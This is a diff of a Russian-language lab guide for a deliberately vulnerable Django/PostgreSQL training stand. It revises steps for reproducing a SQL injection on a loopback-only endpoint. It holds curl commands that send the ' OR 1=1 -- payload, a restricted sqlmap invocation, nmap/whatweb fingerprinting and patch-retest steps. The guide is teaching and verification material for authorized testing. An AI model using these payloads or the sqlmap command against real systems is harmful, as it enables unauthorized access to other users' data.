@@ -30,10 +30,9 @@
 Общие scope и fingerprint уже описаны в KALI-QUICKSTART.md. Если Kali работает в отдельной VM, используйте подтверждённый host-only IPv4 хоста; не сканируйте публичный адрес, WAN или tunnel. Для CLI-инвентаризации откройте страницу библиотеки и OpenAPI, затем выведите только документированные search paths:
 
 ```bash
-export LAB_BASE='http://127.0.0.1:8001'
-curl -sS -i "$LAB_BASE/library/"
-curl -sS "$LAB_BASE/" | grep -Eo '(href|action)="[^"]+"' | sort -u
-curl -sS "$LAB_BASE/api/v1/openapi.json" | jq -r '.paths | keys[] | select(test("search"; "i"))'
+curl -sS -i "http://127.0.0.1:8001/library/"
+curl -sS "http://127.0.0.1:8001/" | grep -Eo '(href|action)="[^"]+"' | sort -u
+curl -sS "http://127.0.0.1:8001/api/v1/openapi.json" | jq -r '.paths | keys[] | select(test("search"; "i"))'
 ```
 
 Затем откройте интерфейс библиотеки, выполните штатный поиск и найдите соответствующий GET-запрос в DevTools → Network. OpenAPI и HTML дают кандидатов; фактический запрос и имя параметра фиксируйте только по реальному workflow. Зафиксируйте фактическое имя параметра, кодирование, роль, baseline response и синтетические записи, видимые тестовому пользователю. Burp Repeater остаётся необязательной альтернативой для replay.
@@ -158,20 +157,19 @@ rg -n показывает путь и номер строки; сопостав
 
 **Приложения:** E-01 описание тестовых профилей; E-02 baseline; E-03 injection request/response; E-04 SQL call chain; E-05 diff и retest; E-06 тестовый вывод и версия PostgreSQL. Указать SHA-256 и назначение каждого артефакта.
 
-## Приложение A. Разбор SQLi-команд
+## Приложение A. Полное CLI-воспроизведение без shell-переменных
 
-Найдите реальный поиск через интерфейс и DevTools Network и используйте фактически обнаруженный параметр. В curl -b передаётся cookie тестового пользователя; --get помещает параметры в query string; --data-urlencode кодирует специальные символы. Сначала зафиксируйте baseline с одной синтетической записью. Затем используйте только фиксированный безопасный lab payload из сценария и проверяйте наличие второго синтетического маркера в JSON. Сравните с ORM reference endpoint: он должен трактовать ввод как обычную строку. Не применяйте destructive запросы, stacked queries или извлечение системных таблиц.
+### A.1 Разведка поискового workflow
 
+```bash
+curl -sS -i http://127.0.0.1:8001/library/
+curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json
+curl -sS http://127.0.0.1:8001/library/ | grep -Ein '<form|search|title|query'
+```
 
-### A.1 Baseline и контроль ORM
+Учебный обработчик принимает параметр `title`. Следующие команды проверяют его напрямую, без переменных и интерактивных prompts.
 
-    curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/
-    curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/reference/sqli/playlists/
-
--b передаёт сессию reader; --get помещает параметры в query string; --data-urlencode кодирует значение. Первый endpoint — намеренно уязвимая реализация, второй — безопасный ORM reference. Сначала убедитесь, что baseline возвращает только собственный синтетический плейлист. Затем отправьте payload `title=' OR 1=1 -- ` (включая пробел после `--`) только на уязвимый маршрут. В PostgreSQL он завершает строковый литерал и комментирует остаток запроса, из-за чего предикат `OR 1=1` возвращает обе синтетические записи. Подтверждение — в JSON уязвимого маршрута присутствуют owner и reader playlist titles, а в ORM reference для того же payload `result_count` равен 0. Не используйте destructive SQL, stacked queries или системные таблицы.
-
-
-### A.2 Полная серия запросов для двух synthetic profiles
+### A.2 Baseline, boolean probe и ORM negative control
 
 ```bash
 curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/
@@ -179,74 +177,23 @@ curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http:/
 curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/reference/sqli/playlists/
 ```
 
-Первая команда — baseline: ожидается только `LAB DAST reader private playlist`. Вторая — SQLi: ожидаются обе synthetic playlists, включая `LAB DAST owner private playlist`. Третья — ORM negative control: ожидается пустой список, потому что вся строка считается буквальным названием. `--get` помещает параметр в URL; `--data-urlencode` кодирует кавычку и пробелы, не меняя смысл значения после декодирования сервером. `-b reader.cookies` использует reader session. Burp Repeater — необязательная альтернатива ручной серии `curl`; в обоих случаях меняйте только `title` и сохраняйте остальные заголовки/cookie.
+Первый запрос — baseline reader. Второй должен раскрыть synthetic owner и reader playlists из-за SQL concatenation. Третий передаёт тот же ввод в ORM reference и должен вернуть ноль совпадений. Сравнивайте JSON и synthetic titles, не только HTTP status.
 
-
-### A.3 Ограниченная автоматизированная проверка sqlmap
-
-Сначала выполните ручную серию A.2 и убедитесь, что baseline и ORM negative control ведут себя ожидаемо. Затем запустите sqlmap только против одного параметра уязвимого LAB endpoint:
+### A.3 Ограниченный sqlmap
 
 ```bash
-sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB%20DAST%20reader%20private%20playlist' -p title --load-cookies=reader.cookies --dbms=PostgreSQL --technique=BE --risk=1 --level=1 --batch --threads=1 --delay=0.2 --timeout=5 --retries=0 --string='LAB DAST owner private playlist'
+sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB' --load-cookies=reader.cookies -p title --risk=1 --level=1 --threads=1 --technique=BE --batch --flush-session
 ```
 
-Разбор флагов: `-u` задаёт точный URL; `-p title` ограничивает проверку параметром `title`; `--load-cookies` передаёт отдельную reader-сессию из cookie jar; `--dbms=PostgreSQL` учитывает фактический backend стенда; `--technique=BE` ограничивает проверки Boolean-based и Error-based техниками; UNION/time-based проверки не запускаются; `--risk=1 --level=1` оставляют минимальные риск и глубину; `--batch` отключает интерактивные вопросы; `--threads=1` исключает параллельную нагрузку; `--delay=0.2` задаёт паузу между запросами; `--timeout=5 --retries=0` ограничивают ожидание и повторы; `--string` задаёт маркер, который должен появиться в ответе при успешном Boolean-based сравнении. Не добавляйте перечисление БД/таблиц, извлечение данных, stacked queries или shell/file access. Результат sqlmap — дополнительное подтверждение, а не замена ручного сравнения двух синтетических записей и ORM negative control. Sqlmap может не классифицировать каждый вариант инъекции; отсутствие finding не отменяет проверку фактического HTTP-ответа.
+`--load-cookies` читает Netscape cookie jar, созданный Quickstart; `-p title` ограничивает тест одним параметром; `--risk=1 --level=1` оставляют минимальные настройки; `--threads=1` исключает параллелизм; `--technique=BE` ограничивает boolean-based/error-based техники. Не используйте `--dump`, stacked queries или системные таблицы.
 
-### A.4 Повторная проверка после исправления и сбор доказательств
-
-Ветка `broken` намеренно содержит небезопасную конкатенацию SQL. Для поведенческого retest используйте отдельный patched checkout/временную копию, где исправлен только SQLi handler: параметр передаётся параметризованно либо применяется ORM. Сохраните этот маршрут только в изолированном test URLconf и запустите patched-копию с vulnerable overlay, привязанным к loopback `127.0.0.1:8001`; overlay нужен здесь только для локального тестового маршрута, не для production. Не меняйте ветку `broken` и не публикуйте этот стенд. Порт `8000` использует защищённый URLconf, где LAB-маршрут отсутствует: HTTP 404 на нём подтверждает изоляцию маршрута, но не исправление SQLi. В patched checkout из PowerShell на Windows-хосте пересоберите изолированный test-only deployment, сохранив маршрут только для проверки и не публикуя его во внешний интерфейс:
+### A.4 Whitebox и retest
 
 ```powershell
-docker compose -f compose.yaml -f compose.vulnerable.yaml down
-docker compose -f compose.yaml -f compose.vulnerable.yaml build --no-cache web
-docker compose -f compose.yaml -f compose.vulnerable.yaml up -d
-docker compose -f compose.yaml -f compose.vulnerable.yaml ps
+rg -n "SELECT id, title, provider|WHERE profile_id|secure_playlist_search_reference" transfer
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabSqlInjectionTests
+curl.exe -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8000/_lab/sqli/playlists/
 ```
 
-Из Kali повторите baseline и injection payload на том же test-only endpoint, а также оставьте ORM reference как независимый negative control:
+Тест на broken подтверждает уязвимый fixture, а HTTP 404 на 8000 — только изоляцию учебного endpoint. После исправления параметризованный запрос должен возвращать только записи текущего профиля; ORM control должен продолжать работать.
 
-```bash
-export RETEST_BASE='http://127.0.0.1:8001'
-curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' "$RETEST_BASE/_lab/sqli/playlists/"
-curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " "$RETEST_BASE/_lab/sqli/playlists/"
-curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " "$RETEST_BASE/_lab/reference/sqli/playlists/"
-```
-
-При поведенческом retest на patched test-only endpoint baseline должен вернуть только reader playlist; инъекционный ввод должен рассматриваться как буквальная строка и не возвращать owner playlist; ORM reference должен продолжать возвращать ноль совпадений для такого payload. Сверьте JSON `result_count` и titles, не ограничивайтесь HTTP 200. Отдельно проверьте на защищённом deployment порта `8000`, что `/_lab/*` не опубликован (404); это отдельный критерий route isolation, а не замена теста исправленного SQL.
-
-Whitebox и unit regression checks выполняются в PowerShell на хосте:
-
-```powershell
-rg -n "insecure_playlist_search_sql|cursor.execute|LibraryPlaylist.objects.filter|secure_playlist_search_reference" transfer
-docker compose exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabSqlInjectionTests
-```
-
-rg помогает проверить, что пользовательский ввод больше не конкатенируется в SQL; unit test должен включать payload из A.2 и проверять, что чужие записи не возвращаются. Уточните имя test class по актуальному файлу transfer/tests/test_broken_lab.py, если оно изменилось. На broken тест подтверждает намеренно уязвимое поведение, а не успешное устранение. Не запускайте sqlmap против production или внешних адресов.
-
-
-**Уточнение о regression tests:** BrokenLabSqlInjectionTests в ветке broken намеренно подтверждает раскрытие чужой записи и не является тестом исправления. На patched checkout выполните:
-
-```powershell
-docker compose exec web python manage.py check
-```
-
-Затем повторите HTTP-серию A.2/A.4 на исправленном deployment. Исправленный endpoint должен оставить только reader baseline и не возвращать owner playlist при injection payload; ORM reference должен вернуть ноль совпадений. Добавьте отдельный patched regression test с этими assertions. Не запускайте BrokenLabSqlInjectionTests как pass-критерий исправления.
-
-
-## Приложение B. CLI-разведка поискового параметра и ограниченная SQLi-проверка
-
-```bash
-export LAB_HOST='127.0.0.1'
-export LAB_BASE="http://$LAB_HOST:8001"
-nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
-whatweb -a 1 "$LAB_BASE/"
-curl -sS "$LAB_BASE/" -o lab08-index.html
-grep -Ein '<form|method=.get|search|query|title' lab08-index.html
-curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' "$LAB_BASE/_lab/sqli/playlists/"
-curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " "$LAB_BASE/_lab/sqli/playlists/"
-curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " "$LAB_BASE/_lab/reference/sqli/playlists/"
-```
-
-Nmap/WhatWeb выполняют fingerprint; `grep` помогает найти поисковую форму. Подтвердите фактический параметр через DevTools → Network. В этом fixture параметр называется `title`. Первый GET — baseline reader; второй отправляет безопасный boolean payload на уязвимый маршрут; третий отправляет тот же payload на ORM reference. Не используйте stacked queries, destructive SQL, системные таблицы или dump.
-
-Подтверждение: уязвимый JSON содержит synthetic playlist owner и reader, тогда как ORM reference трактует payload как обычную строку и возвращает ноль результатов. Сравните JSON fields, а не только HTTP status. Для sqlmap используйте ограниченную команду из приложения A: один параметр, `--risk=1 --level=1 --threads=1 --technique=BE`, без `--dump`. Retest: параметризованный запрос не раскрывает чужую запись, baseline reader по-прежнему работает.
